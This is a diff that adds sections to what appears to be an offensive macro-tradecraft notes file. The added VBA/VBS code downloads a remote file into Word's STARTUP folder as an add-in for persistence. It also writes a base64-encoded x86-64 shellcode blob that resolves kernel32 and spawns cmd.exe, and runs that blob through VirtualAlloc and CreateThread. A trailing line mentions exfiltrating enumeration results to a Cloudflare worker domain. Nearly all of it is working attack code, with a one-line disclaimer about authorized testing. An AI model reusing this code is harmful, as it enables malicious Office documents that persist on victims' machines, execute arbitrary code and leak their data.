@@ -1585,6 +1585,199 @@ Public Sub Main()
 End Sub
 ```
 
+### Stealthier way to spawn cmd.exe - shellcode from vbs
+```vbs
+' ============================================================
+'  Download a file
+' ============================================================
+Function DownloadFile(sURL, sPath)
+    Dim oHTTP
+    Set oHTTP = CreateObject("MSXML2.XMLHTTP")
+    oHTTP.Open "GET", sURL, False
+    oHTTP.Send
+
+    If oHTTP.Status = 200 Then
+        Dim oStream
+        Set oStream = CreateObject("ADODB.Stream")
+        oStream.Type = 1 ' adTypeBinary
+        oStream.Open
+        oStream.Write oHTTP.responseBody
+        oStream.SaveToFile sPath, 2 ' adSaveCreateOverWrite
+        oStream.Close
+        Set oStream = Nothing
+        DownloadFile = True
+    Else
+        DownloadFile = False
+    End If
+
+    Set oHTTP = Nothing
+End Function
+
+' ============================================================
+'  Downloading the template
+' ============================================================
+Private Function DownloadTemplate() As String
+Dim sURL
+    sURL = "https://stelteru.github.io/Normal.dotm"
+
+    Set fso = CreateObject("Scripting.FileSystemObject")
+    If Not fso.FolderExists(Environ$("APPDATA") & "\Microsoft\Word\STARTUP") Then
+        fso.CreateFolder Environ$("APPDATA") & "\Microsoft\Word\STARTUP"
+    End If
+
+    If DownloadFile(sURL, Environ$("APPDATA") & "\Microsoft\Word\STARTUP\normal.wll") Then
+        DownloadTemplate = "Template downloaded" & vbCrLf
+    Else
+        DownloadTemplate = "Template failed to download" & vbCrLf
+    End If
+    Exit Function
+
+ErrHandler:
+    DownloadTemplate = "  (error: " & Err.Description & ")" & vbCrLf
+End Function
+```
+
+### Alternative: Persistence via Word Addins (write via b64 decode)
+Save the sc file
+```vbs
+Function WriteBase64ToFile(sBase64, sPath)
+    Dim oXML, oNode, oStream
+
+    Set oXML = CreateObject("MSXML2.DOMDocument")
+    Set oNode = oXML.CreateElement("b64")
+    oNode.DataType = "bin.base64"
+    oNode.Text = sBase64
+
+    Set oStream = CreateObject("ADODB.Stream")
+    oStream.Type = 1 ' adTypeBinary
+    oStream.Open
+    oStream.Write oNode.nodeTypedValue
+    oStream.SaveToFile sPath, 2 ' adSaveCreateOverWrite
+    oStream.Close
+
+    Set oStream = Nothing
+    Set oNode = Nothing
+    Set oXML = Nothing
+End Function
+
+Public Sub Main()
+    Dim sBase64
+    sBase64 = ""
+    sBase64 = sBase64 & "VUiNDYACAABXVlNIg+wo6JwAAABIjQ16AgAASInD6I0AAABIicZIhdt1B0iF9nUR"
+    sBase64 = sBase64 & "6xxIidnoBgEAAEiFwHVI6+pIifHo9wAAAEiFwHU5ZUiLBCVgAAAASItAGEiLeCBI"
+    sBase64 = sBase64 & "jWgg6wxIi08gSDnLdQpIiz9IOf117+slSDnOdPHovgAAAEiFwHTnSIPEKLoBAAAA"
+    sBase64 = sBase64 & "SI0NDQIAAFteX13/4EiDxCi4ABAAAFteX13DkA8fQABXVlNlSIsEJWAAAABIi0AY"
+    sBase64 = sBase64 & "SI1wIEiLQCBIOfB0YEiLWFBIhdt0UkSLQEhFMclmQdHoRQ+3wEKKFAlFOcFzMITS"
+    sBase64 = sBase64 & "dDZmRoscS0GNe79FjVMgQID/GkUPQ9NEjVq/QYD7GXcDg8IgRDjSdQ9J/8Hrx4TS"
+    sBase64 = sBase64 & "dQZIi0Ag6wdIiwDrmzHAW15fw5CQkJCQkJCQkJCQkJBBVUFUVVdWU0iJy0iNDS4B"
+    sBase64 = sBase64 & "AABIg+xIZoE7TVp1D0hjQzxIAdiBOFBFAAB0BzHA6fwAAACLkIgAAABEi4iMAAAA"
+    sBase64 = sBase64 & "hdJ06InQSAHYRItQIItwJIt4HESLaBgxwEkB2kQ56HPLRYscgkUxwEkB20eKJANC"
+    sBase64 = sBase64 & "iiwBRYTkdA1J/8BBOOx06+miAAAAQITtD4WZAAAASAHASAHYD7cEMEiNBIOLPDg5"
+    sBase64 = sBase64 & "10iNBDsPgoQAAABBAdFEOc9zfDH2ihQwhNJ0GID6LnQcSIP+Gg+EYf///4hUNCBI"
+    sBase64 = sBase64 & "/8br4YD6Lg+FT////4nwSI1MJCDGRAQgLo1GAcZEBCBkjUYCxkQEIGyNRgPGRAQg"
+    sBase64 = sBase64 & "bI1GBMZEBCAA6GL+//9IhcAPhBX///9IjUw3AUgB2UiJw+nv/v//SP/A6S3///9I"
+    sBase64 = sBase64 & "g8RIW15fXUFcQV3DkJCQkFdpbkV4ZWMAa2VybmVsMzIuZGxsAGtlcm5lbGJhc2Uu"
+    sBase64 = sBase64 & "ZGxsAGNtZC5leGUAAAAAAA=="
+    
+    WriteBase64ToFile sBase64, "C:\Users\Public\sc.bin"
+End Sub
+```
+Run the sc file
+```vbs
+Option Explicit
+
+' ---------------------------------------------------------------------------
+' sc.bin loader (x86-64 shellcode)
+'
+' Import this module (File > Import File), then run RunScBin from the
+' Immediate window or bind it to a shape.
+'
+' Requirements:
+'   - 64-bit Office (the blob is x86-64)
+'   - macros enabled for the document
+'   - sc.bin on disk, path passed at the prompt
+'
+' The blob allocates its own buffers, resolves kernel32 from the PEB and
+' blocks forever in ReadDirectoryChangesW. It keeps running while this Office
+' process is alive; closing Word/Excel ends the thread and drops its handles.
+'
+' For authorized security testing only.
+' ---------------------------------------------------------------------------
+
+Private Declare PtrSafe Function VirtualAlloc Lib "kernel32" ( _
+    ByVal lpAddress As LongPtr, _
+    ByVal dwSize As LongPtr, _
+    ByVal flAllocationType As Long, _
+    ByVal flProtect As Long) As LongPtr
+
+Private Declare PtrSafe Function CreateThread Lib "kernel32" ( _
+    ByVal lpThreadAttributes As LongPtr, _
+    ByVal dwStackSize As LongPtr, _
+    ByVal lpStartAddress As LongPtr, _
+    ByVal lpParameter As LongPtr, _
+    ByVal dwCreationFlags As Long, _
+    ByVal lpThreadId As LongPtr) As LongPtr
+
+Private Declare PtrSafe Sub CopyMemory Lib "kernel32" Alias "RtlMoveMemory" ( _
+    ByVal Destination As LongPtr, _
+    ByRef Source As Any, _
+    ByVal Length As LongPtr)
+
+Private Const MEM_COMMIT            As Long = &H1000
+Private Const MEM_RESERVE           As Long = &H2000
+Private Const PAGE_EXECUTE_READWRITE As Long = &H40
+
+Public Sub RunScBin()
+    Dim path As String
+
+    path = InputBox("Path to sc.bin:", "sc.bin", "C:\Users\Public\sc.bin")
+    If Len(path) = 0 Then Exit Sub
+    RunBlob path
+End Sub
+
+Public Sub RunBlob(ByVal path As String)
+
+#If Win64 Then
+    ' 64-bit Office: matches the blob.
+#Else
+    MsgBox "sc.bin is x86-64 shellcode; use 64-bit Office."
+    Exit Sub
+#End If
+
+    Dim f As Integer
+    Dim n As Long
+    Dim buf() As Byte
+    Dim mem As LongPtr
+
+    f = FreeFile
+    Open path For Binary Access Read As #f
+    n = LOF(f)
+    If n = 0 Then
+        Close #f
+        MsgBox "Empty file: " & path
+        Exit Sub
+    End If
+    ReDim buf(0 To n - 1)
+    Get #f, , buf
+    Close #f
+
+    mem = VirtualAlloc(0, n, MEM_COMMIT Or MEM_RESERVE, PAGE_EXECUTE_READWRITE)
+    If mem = 0 Then
+        MsgBox "VirtualAlloc failed: " & Err.LastDllError
+        Exit Sub
+    End If
+
+    CopyMemory mem, buf(0), n
+
+    If CreateThread(0, 0, mem, 0, 0, 0) = 0 Then
+        MsgBox "CreateThread failed: " & Err.LastDllError
+        Exit Sub
+    End If
+
+    Debug.Print "sc.bin started at 0x" & Hex(mem) & " (" & n & " bytes)"
+End Sub
+```
+
 ### All in one
 Performs all the enumeration functions, saves the results in a string and exfiltrates it to a CloudFlare worker domain - pastes.stelter.workers.dev
 ```vbs
